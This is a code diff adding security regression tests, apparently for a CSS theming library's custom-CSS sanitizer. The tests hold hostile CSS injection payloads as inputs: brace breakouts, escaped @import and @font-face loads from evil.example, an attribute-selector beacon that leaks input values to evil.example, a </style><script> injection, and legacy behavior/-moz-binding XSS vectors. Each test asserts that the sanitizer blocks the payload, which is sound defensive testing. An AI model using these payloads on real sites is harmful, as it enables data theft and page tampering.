@@ -8,6 +8,7 @@ import {
   derive,
   DeriveThemeVars,
   emitOverlayCss,
+  emitScopedCustomCss,
   FAMILY_ANCHOR,
   generateBrandRamp,
   generateNeutralRamp,
@@ -212,6 +213,112 @@ describe('derived extras', () => {
     const tail = emitOverlayCss('acme', t, { customCss: '.b { color: blue; }\n@import url(y.css)' });
     expect(tail).not.toContain('@import');
     expect(tail).toContain('.b { color: blue; }');
+  });
+
+  it('SEC-59: rejects unbalanced braces, strips escaped @import/@font-face, blocks url()/expression(), and sanitizes EmitOverlayCss keys/values/themeId', () => {
+    // Unbalanced brace breakout must fail closed (empty custom CSS output)
+    const breakout = emitOverlayCss('acme', t, {
+      customCss: '} body { display: none !important; } [data-theme-overlay="acme"] { color: red; }',
+    });
+    expect(breakout).not.toContain('display: none');
+    expect(breakout.match(/\[data-theme-overlay="acme"\]/g)?.length).toBe(1);
+
+    // Block-form @import { a: 1; } must NOT stop at the inner `;` and leave an unmatched `}` that escapes the overlay wrapper
+    const blockImportBreakout = emitOverlayCss('acme', t, {
+      customCss: '@import { a: 1; } body { display: none !important; } .x { color: green; }',
+    });
+    expect(blockImportBreakout).not.toContain('@import');
+    expect(blockImportBreakout).not.toMatch(/\[data-theme-overlay="acme"\]\s*\{\s*\}/);
+    // Verify no rule escapes the `[data-theme-overlay="acme"] { ... }` wrapper: every brace after the custom block header stays at depth >= 1 until the final `}`
+    const customSectionIdx = blockImportBreakout.lastIndexOf('[data-theme-overlay="acme"] {');
+    const customSection = blockImportBreakout.slice(customSectionIdx);
+    let depth = 0;
+    let exitedWrapperEarly = false;
+    let sawOpen = false;
+    for (let idx = 0; idx < customSection.length; idx++) {
+      if (customSection[idx] === '{') {
+        depth++;
+        sawOpen = true;
+      } else if (customSection[idx] === '}') {
+        depth--;
+        if (sawOpen && depth === 0 && customSection.slice(idx + 1).trim().length > 0) {
+          exitedWrapperEarly = true;
+        }
+      }
+    }
+    expect(exitedWrapperEarly).toBe(false);
+    expect(depth).toBe(0);
+
+    // CSS-escaped @import and @font-face must be stripped
+    const escapedAtRules = emitOverlayCss('acme', t, {
+      customCss: '@\\69mport url("https://evil.example/a.css");\n@\\66ont-face { font-family: x; src: url("https://evil.example/f.woff2"); }\n.safe { color: green; }',
+    });
+    expect(escapedAtRules).not.toContain('evil.example');
+    expect(escapedAtRules).not.toContain('font-face');
+    expect(escapedAtRules).toContain('.safe { color: green; }');
+
+    // External url() / escaped u\72l() / </style> inside scoped rules must be rejected
+    const beacon = emitOverlayCss('acme', t, {
+      customCss: 'input[value^="a"] { background: u\\72l("https://evil.example/leak?c=a"); }',
+    });
+    expect(beacon).not.toContain('evil.example');
+    expect(beacon).not.toContain('input[value');
+
+    const closeStyle = emitOverlayCss('acme', t, {
+      customCss: '.x { content: "</style><script>alert(1)</script>"; }',
+    });
+    expect(closeStyle).not.toContain('<script>');
+
+    // EmitOverlayCss sanitizes themeId and filters unsafe override keys/values
+    const sanitized = emitOverlayCss('acme"] { } body { color: red; } [x="', t, {
+      overrides: {
+        '--mj-brand-primary': '#112233',
+        '--mj-bad-breakout': '#fff; } body { background: red } .x { --a: 1',
+        '--mj-bad-url': 'url(https://evil.example/x.png)',
+        'not-a-custom-prop': 'red',
+      },
+    });
+    expect(sanitized).toContain('--mj-brand-primary: #112233;');
+    expect(sanitized).not.toContain('background: red');
+    expect(sanitized).not.toContain('evil.example');
+    expect(sanitized).not.toContain('not-a-custom-prop');
+    expect(sanitized).not.toContain('body { color: red; }');
+  });
+
+  it('SEC-59 red-team regressions: blocks unescaped newlines in strings, @keyframes semicolon splice, and outside-quote escape desync', () => {
+    // Breakout A: unescaped \n, \r, \f inside CSS string terminates string per CSS Syntax §4.3.5
+    for (const nl of ['\n', '\r', '\f']) {
+      const newlineBreakout = emitOverlayCss('acme', t, {
+        customCss: `.a { content: "${nl}} } body { display: none !important; } .x { content: " ; }`,
+      });
+      expect(newlineBreakout).not.toContain('display: none');
+      expect(newlineBreakout.match(/\[data-theme-overlay="acme"\]/g)?.length).toBe(1);
+    }
+
+    // Breakout B: malformed `@keyframes x; body { ... }` must NOT splice `body { ... }` into top-level hoisted CSS
+    const semicolonSplice = emitOverlayCss('acme', t, {
+      customCss: '@keyframes x; body { display: none !important; }',
+    });
+    const lastOverlayIdx = semicolonSplice.lastIndexOf('[data-theme-overlay="acme"] {');
+    const bodyRuleIdx = semicolonSplice.indexOf('body { display: none !important; }');
+    expect(semicolonSplice).not.toContain('@keyframes x');
+    // Either rejected completely or strictly contained INSIDE the final [data-theme-overlay="acme"] { ... } block
+    expect(bodyRuleIdx === -1 || bodyRuleIdx > lastOverlayIdx).toBe(true);
+
+    // Escape desync: outside-quote backslash escape (e.g. `\"` or `\{`) must not desync quote/brace depth in splitAndSanitizeAtRules
+    const escapedOutsideQuote = emitOverlayCss('acme', t, {
+      customCss: '.a\\{b { color: red; } .c\\"" { color: blue; }',
+    });
+    // `.""` has an unmatched unescaped quote, so it must fail closed; escaped `\{` alone stays balanced & scoped
+    expect(escapedOutsideQuote.match(/\[data-theme-overlay="acme"\]/g)?.length).toBe(1);
+
+    const escapedIdent = emitOverlayCss('acme', t, {
+      customCss: '.a\\{b { color: red; } @keyframes spin { from { opacity: 0; } to { opacity: 1; } }',
+    });
+    expect(escapedIdent).toContain('@keyframes spin');
+    expect(escapedIdent).toContain('.a\\{b { color: red; }');
+    const escapedIdentOverlayIdx = escapedIdent.lastIndexOf('[data-theme-overlay="acme"] {');
+    expect(escapedIdent.indexOf('.a\\{b')).toBeGreaterThan(escapedIdentOverlayIdx);
   });
 });
 
@@ -428,5 +535,16 @@ describe('degenerate + override inputs', () => {
     expect(oklchToHex({ l: 0.5, c: 0.1, h: NaN })).toMatch(VALID_HEX);
     expect(oklchToHex({ l: NaN, c: NaN, h: Infinity })).toMatch(VALID_HEX);
     expect(mixHex('#112233', '#ffffff', NaN)).toBe('#112233');
+  });
+
+  it('preserves standard scroll-behavior and overscroll-behavior while still blocking legacy IE behavior and -moz-binding', () => {
+    const safeCss = 'a { scroll-behavior: smooth; overscroll-behavior: contain; }';
+    const scoped = emitScopedCustomCss('[data-theme-overlay="t1"]', safeCss);
+    expect(scoped).toContain('scroll-behavior: smooth');
+    expect(scoped).toContain('overscroll-behavior: contain');
+
+    expect(emitScopedCustomCss('[data-theme-overlay="t1"]', 'a { behavior: url(xss.htc); }')).toBe('');
+    expect(emitScopedCustomCss('[data-theme-overlay="t1"]', 'a { behavior: foo; }')).toBe('');
+    expect(emitScopedCustomCss('[data-theme-overlay="t1"]', 'a { -moz-binding: url(x.xml); }')).toBe('');
   });
 });
